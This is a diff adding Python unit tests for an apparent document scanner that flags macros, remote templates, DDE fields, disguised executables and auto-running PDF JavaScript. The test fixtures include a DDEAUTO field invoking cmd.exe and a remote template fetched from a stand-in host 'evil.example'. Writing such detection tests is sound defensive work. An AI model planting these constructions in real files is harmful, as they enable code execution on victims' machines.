@@ -43,6 +43,50 @@ class Pure(unittest.TestCase):
             self.assertIn("isn't a file", F.check(os.path.join(d, "missing.txt")))
 
 
+def _zip(path, files):
+    import zipfile
+    with zipfile.ZipFile(path, "w") as z:
+        for n, b in files.items():
+            z.writestr(n, b)
+
+
+class ActiveContent(unittest.TestCase):
+    """Blueprint 365: macros, remote templates, DDE and PDF actions are found without opening the file in Office/a reader."""
+    def setUp(self):
+        self.d = tempfile.mkdtemp()
+        self.addCleanup(__import__("shutil").rmtree, self.d, True)
+
+    def p(self, name):
+        return os.path.join(self.d, name)
+
+    def test_clean_docx(self):
+        _zip(self.p("a.docx"), {"word/document.xml": "<w:document><w:t>hello</w:t></w:document>",
+                                "word/_rels/document.xml.rels": '<Relationship Type=".../hyperlink" Target="https://x.example" TargetMode="External"/>'})
+        self.assertEqual(F.inspect(self.p("a.docx")), [])
+        self.assertIn("Nothing alarming", F.check(self.p("a.docx")))
+
+    def test_macro_remote_template_and_dde(self):
+        _zip(self.p("invoice.docm"), {"word/vbaProject.bin": b"\x00", "word/document.xml": '<w:instrText xml:space="preserve"> DDEAUTO c:\\windows\\system32\\cmd.exe</w:instrText>',
+                                      "word/_rels/settings.xml.rels": '<Relationship Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="http://evil.example/t.dotm" TargetMode="External"/>'})
+        found = F.inspect(self.p("invoice.docm"))
+        self.assertEqual(len(found), 3, found)
+        out = F.check(self.p("invoice.docm"))
+        self.assertIn("contains MACROS", out)
+        self.assertIn("Be careful", out)
+
+    def test_fake_office_file(self):
+        open(self.p("report.xlsx"), "wb").write(b"MZ this is really a program")
+        self.assertIn("isn't a valid Office file", F.inspect(self.p("report.xlsx"))[0])
+        open(self.p("old.doc"), "wb").write(F.OLE_MAGIC + "Macros".encode("utf-16-le"))
+        self.assertIn("MACROS", F.inspect(self.p("old.doc"))[0])
+
+    def test_pdf_actions(self):
+        open(self.p("a.pdf"), "wb").write(b"%PDF-1.7 1 0 obj << /OpenAction 2 0 R >> 2 0 obj << /S /JavaScript /JS (app.alert(1)) >>")
+        self.assertEqual(F.inspect(self.p("a.pdf")), ["contains JavaScript", "runs that automatically when opened"])
+        open(self.p("b.pdf"), "wb").write(b"%PDF-1.7 plain text")
+        self.assertEqual(F.inspect(self.p("b.pdf")), [])
+
+
 class ModulePath(unittest.TestCase):
     def test_pwsh7_module_folders_are_dropped_for_windows_powershell(self):
         from pacman_ai.winapp import winps
